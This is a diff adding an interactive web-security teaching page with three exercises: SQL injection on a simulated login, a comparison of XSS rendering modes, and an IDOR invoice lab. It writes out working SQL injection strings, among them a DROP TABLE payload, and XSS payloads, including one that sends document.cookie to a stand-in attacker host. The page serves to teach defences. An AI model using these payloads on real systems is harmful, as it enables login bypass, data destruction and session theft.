@@ -1,0 +1,53 @@
+<!--
+title: Vulnerability Lab
+topic: security-vulnerabilities
+desc: Break into a login form with SQL injection and close the hole with a parameterised query, see exactly where an XSS payload would run under three rendering strategies, and read other people's invoices through an IDOR.
+blurb: Break a login with SQL injection, find where XSS would run, and read someone else's invoice.
+-->
+<section id="sqli" title="SQL injection: logging in without a password">
+<p>The login handler below builds its SQL by gluing your input into a string. Type, or use a payload, and watch the query the database actually receives. The database here is simulated, so nothing is harmed.</p>
+<div class="wd">
+<div class="wd-ctl">
+<div class="ctl"><span>Username</span><input type="text" id="q-user" value="ana" spellcheck="false" style="font:inherit;font-family:var(--f-mono);font-size:14px;border:1.5px solid var(--line);border-radius:9px;padding:5px 8px;width:230px"></div>
+<div class="ctl"><span>Password</span><input type="text" id="q-pass" value="tulip42" spellcheck="false" style="font:inherit;font-family:var(--f-mono);font-size:14px;border:1.5px solid var(--line);border-radius:9px;padding:5px 8px;width:200px"></div>
+<div class="ctl"><span>Query style</span><div class="seg" id="q-mode"><button data-v="concat" aria-pressed="true">String concatenation</button><button data-v="param">Parameterised</button></div></div>
+<div class="btns" id="q-pay"><button class="btn-s" type="button" data-u="admin' --" data-p="anything">admin' --</button><button class="btn-s" type="button" data-u="' OR 1=1 --" data-p="x">' OR 1=1 --</button><button class="btn-s" type="button" data-u="bo" data-p="x' OR 'a'='a">password: x' OR 'a'='a</button><button class="btn-s" type="button" data-u="'; DROP TABLE users; --" data-p="x">'; DROP TABLE users; --</button><button class="btn-s" type="button" data-u="O'Brien" data-p="x">O'Brien</button></div>
+</div>
+<div class="wd-body">
+<pre class="plan" id="q-sql"></pre>
+<div class="verdict" id="q-res"></div>
+</div>
+</div>
+<div class="try"><b>Notice</b><ul><li>Even an innocent name like <b>O'Brien</b> breaks the concatenated query. Parameterised queries send the SQL and the values separately, so input can never change the query's structure: no escaping to get wrong.</li></ul></div>
+</section>
+
+<section id="xss" title="Cross-site scripting: where would the script run?">
+<p>A blog shows visitors' comments. If a comment is inserted into the page as HTML, its markup becomes part of the page, scripts included, and they run with your session. Pick how the page renders comments. (The preview is built safely: nothing here actually runs.)</p>
+<div class="wd">
+<div class="wd-ctl">
+<div class="ctl"><span>Page renders comments with</span><div class="seg" id="x-mode"><button data-v="html" aria-pressed="true">innerHTML</button><button data-v="text">textContent</button><button data-v="sanitise">Sanitiser (allow b, i, a)</button></div></div>
+<div class="btns" id="x-pay"><button class="btn-s" type="button">&lt;b&gt;Great&lt;/b&gt; post!</button><button class="btn-s" type="button">&lt;img src=x onerror="fetch('https://evil.example/?c='+document.cookie)"&gt;</button><button class="btn-s" type="button">&lt;script&gt;alert(1)&lt;/script&gt;</button><button class="btn-s" type="button">&lt;a href="javascript:alert(1)"&gt;my site&lt;/a&gt;</button><button class="btn-s" type="button">&lt;svg onload=alert(1)&gt;</button></div>
+</div>
+<div class="wd-body">
+<textarea class="codebox" id="x-src" spellcheck="false" style="min-height:64px"></textarea>
+<p class="note" style="margin:10px 0 4px"><b>What visitors get</b></p>
+<div id="x-view" style="border:1px solid var(--line);border-radius:10px;padding:10px 12px;background:var(--paper);min-height:44px;overflow-wrap:anywhere"></div>
+<div class="verdict" id="x-res"></div>
+</div>
+</div>
+</section>
+
+<section id="idor" title="Broken access control: whose invoice is this?">
+<p>You are logged in as <b>Alice</b> (user 7). Your invoice is <code>/api/invoices/1001</code>. The ids are sequential. What stops you from reading invoice 1002?</p>
+<div class="wd">
+<div class="wd-ctl">
+<div class="ctl"><span>Request</span><div class="btns"><button class="btn-s" id="i-prev" type="button">−</button><code id="i-url" style="align-self:center;font-size:14px"></code><button class="btn-s" id="i-next" type="button">+</button></div></div>
+<label class="chk"><input type="checkbox" id="i-check"> Server checks the invoice belongs to the caller</label>
+</div>
+<div class="wd-body"><pre class="plan" id="i-res"></pre><div class="verdict" id="i-verdict"></div></div>
+</div>
+</section>
+
+<section id="owasp" title="Name that vulnerability">
+<div class="wd"><div class="wd-body" id="s-sort"></div></div>
+</section>
